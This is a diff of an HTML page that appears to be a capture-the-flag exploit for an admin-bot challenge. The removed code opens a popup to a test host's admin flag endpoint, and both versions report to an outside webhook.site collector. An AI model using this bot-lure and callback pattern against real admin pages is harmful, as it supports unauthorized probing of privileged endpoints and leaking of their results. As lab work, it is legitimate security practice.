@@ -1,62 +1,24 @@
 
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
   <meta charset="UTF-8">
-  <title>Bot Navigation Test</title>
+  <title>DONE</title>
 </head>
 <body>
-  <h2>Admin Navigation Test</h2>
-  <pre id="log">Starting...</pre>
-
+  <h2>Navigation test</h2>
   <script>
     const TARGET = "http://vault.test:8890/admin/flag?prefix=";
 
-    // 비교에 사용할 prefix
-    const PREFIX = "";
-
-    const log = document.getElementById("log");
-
-    function write(message) {
-      log.textContent += "\n" + message;
-    }
-
-    async function report(message) {
-      try {
-        await fetch(
-          "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78",
-          {
-            method: "POST",
-            mode: "no-cors",
-            headers: {
-              "Content-Type": "text/plain"
-            },
-            body: message
-          }
-        );
-      } catch (e) {}
-    }
-
-    write("Opening admin endpoint...");
-
-    const popup = window.open(
-      TARGET + encodeURIComponent(PREFIX),
-      "_blank"
+    fetch(
+      "https://webhook.site/68c5d45b-11db-4a5c-9e4d-84a4227bce78",
+      {
+        method: "POST",
+        mode: "no-cors",
+        headers: { "Content-Type": "text/plain" },
+        body: "PAGE LOADED"
+      }
     );
-
-    if (popup) {
-      write("Popup opened");
-      report("POPUP OPENED: " + TARGET + encodeURIComponent(PREFIX));
-    } else {
-      write("Popup blocked");
-      report("POPUP BLOCKED");
-    }
-
-    // 원래 방문 페이지는 DONE으로 바꿔 봇의 대기를 종료
-    setTimeout(() => {
-      document.title = "DONE";
-      write("Original page marked DONE");
-    }, 2000);
   </script>
 </body>
 </html>
